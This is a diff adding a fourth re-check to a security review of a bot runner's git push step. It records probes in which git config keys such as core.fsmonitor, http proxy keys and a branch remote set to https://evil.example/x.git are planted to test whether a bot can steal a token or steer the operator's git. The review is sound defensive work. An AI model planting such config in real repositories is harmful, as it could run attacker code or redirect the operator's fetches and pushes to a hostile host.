@@ -163,4 +163,54 @@ The merge kept the integration branch's signal handler (`markProcessStopping`, `
 
 Open after third re-check: P1 F-014. P2 F-005 (macOS part), F-015.
 
-COUNTS p0=0 p1=1
+## Fourth re-check of b4a30fb9bd2 (after merge 4b5fb764af3)
+
+A narrow check of `git diff 4b5fb764af3..b4a30fb9bd2`. Every probe ran with tsx against the worktree's `lib/pull-request.ts`, with a throwaway state root under the scratchpad set as `SKILLED_BOTS_STATE_ROOT`, and the folder was removed afterwards.
+
+### Status
+
+| ID | Status | Evidence |
+|----|--------|----------|
+| F-014 | Fixed | The baseline is taken, kept and read on resume only when `definition.pullRequest` is set. The tree-less baseline is gone, and the comparison runs only for a tree with a baseline. REQ-007 is unchanged and now true. AC-007 and the guide match it, and the every-run comparison is recorded as a proposed follow-up in `implementation-summary.md`. |
+| F-015 | Fixed | The drift comparison no longer refuses the push. Only the step's own check does. `sharedConfigChanges` skips `branch.<own>.*`, with the subsection compared exactly against the runner-given `tree.branch`, case-sensitive. The notice reads "This repository's git config changed during run <id> of bot <bot>". |
+
+### The security property, now that drift does not refuse the push
+
+- **Two-run token theft, rerun once more:** `refused` / `push-config-refused` / `http.*.proxy`, with `fake API requests: 0`. Transport keys are refused by the step itself whatever the baseline says, so dropping the drift refusal loses nothing here.
+- **Keys planted in the same run are still refused by the step's check:**
+  - `core.fsmonitor=/tmp/x` gives `core.fsmonitor`.
+  - `push.followTags=true` gives `push.followtags`.
+  - `submodule.recurse=true` gives `submodule.recurse`.
+  - `branch.<own>.pushRemote` gives `branch.<own>.pushremote`.
+
+  Each one stays a refusal, not just a notice.
+- **Keys planted in an earlier run pass the step only when they are outside the transport families.** Those are pinned on the command line (hooks, fsmonitor, signature programs, signing, submodule recursion, tag following) or never read by the push. I verified this key by key in the third re-check and stand by that table.
+- **Own-branch keys cannot steer the push:**
+  - I set `branch.bots/fix.remote` and `branch.bots/fix.pushRemote` to another bare repository, plus `remote.pushDefault` to it and `push.default=upstream`.
+  - The pinned push exited 0 and wrote `refs/heads/bots/fix` only to the explicit URL. The other repository received nothing.
+  - An explicit URL and refspec make git ignore all of those keys.
+- **The exemption cannot be stretched to another branch.** The bot's tree was named `bots/a.b`, a dotted name, and these keys were planted in its run:
+  - `branch.bots/a.b.merge`
+  - `branch.bots/a.merge`
+  - `branch.bots/a.b.c.merge`
+  - `branch.bots/a.B.merge`
+  - `branch.main.pushRemote`
+  - `branch.bots/a.b/x.remote`
+
+  Only the exact `branch.bots/a.b.merge` was left out. Every other key was reported (shown masked as `branch.*.merge`, `branch.*.pushremote`, `branch.*.remote`). Git variable names cannot contain a dot, and the subsection is the text between the first and last dot, so a prefix, a suffix or a case change never matches. The branch name is the runner's, and `BRANCH_NAME_PATTERN` admits no quote or backslash, so subsection quoting cannot play a part.
+
+### New finding
+
+| ID | Severity | File:line | What is wrong | Why it matters | Suggested fix |
+|----|----------|-----------|---------------|----------------|---------------|
+| F-016 | P2 | `runtime/lib/pull-request.ts` `ownBranchKey` and `sharedConfigChanges`, with `BRANCH_UPSTREAM_KEY` | The exemption covers every `branch.<own>.*` key, values included. A bot can set `branch.<own>.remote=https://evil.example/x.git`. The step's check passes it (it is an upstream key), and the notice leaves it out. Probe: step check `null`, drift notice `[]`. The bot's branch stays in the operator's repository after the run. | The PR push is not affected (confirmed above). But if the operator later checks out the bot's branch and runs `git pull`, git fetches and merges from the attacker's URL, and `git push` would go there too, with nothing telling the operator. That steers the operator's own git commands, not the token. `branch.<own>.pushRemote` is refused by the step, but it is also missing from the notice. | Exempt only `branch.<own>.merge`, and `branch.<own>.remote` when its value is a configured remote name with no `/` or `:` (such as `origin` or `.`). Keep reporting a URL-valued remote and any `pushRemote`, `rebase` or other variable of the own branch. Add a probe-style test that plants a URL-valued own-branch remote and expects the notice. |
+
+### Fourth re-check runs
+
+- `npx vitest run --no-coverage tests/pull-request.vitest.ts tests/runner.vitest.ts tests/github-app.vitest.ts tests/bot-check.vitest.ts`: `Test Files 4 passed (4), Tests 216 passed (216)`.
+- `npm run typecheck`: exit 0.
+- Comment hygiene on the new code lines: no spec paths, phase numbers or finding ids.
+
+Open after fourth re-check: P0 none, P1 none. P2 F-005 (macOS part), F-016.
+
+COUNTS p0=0 p1=0
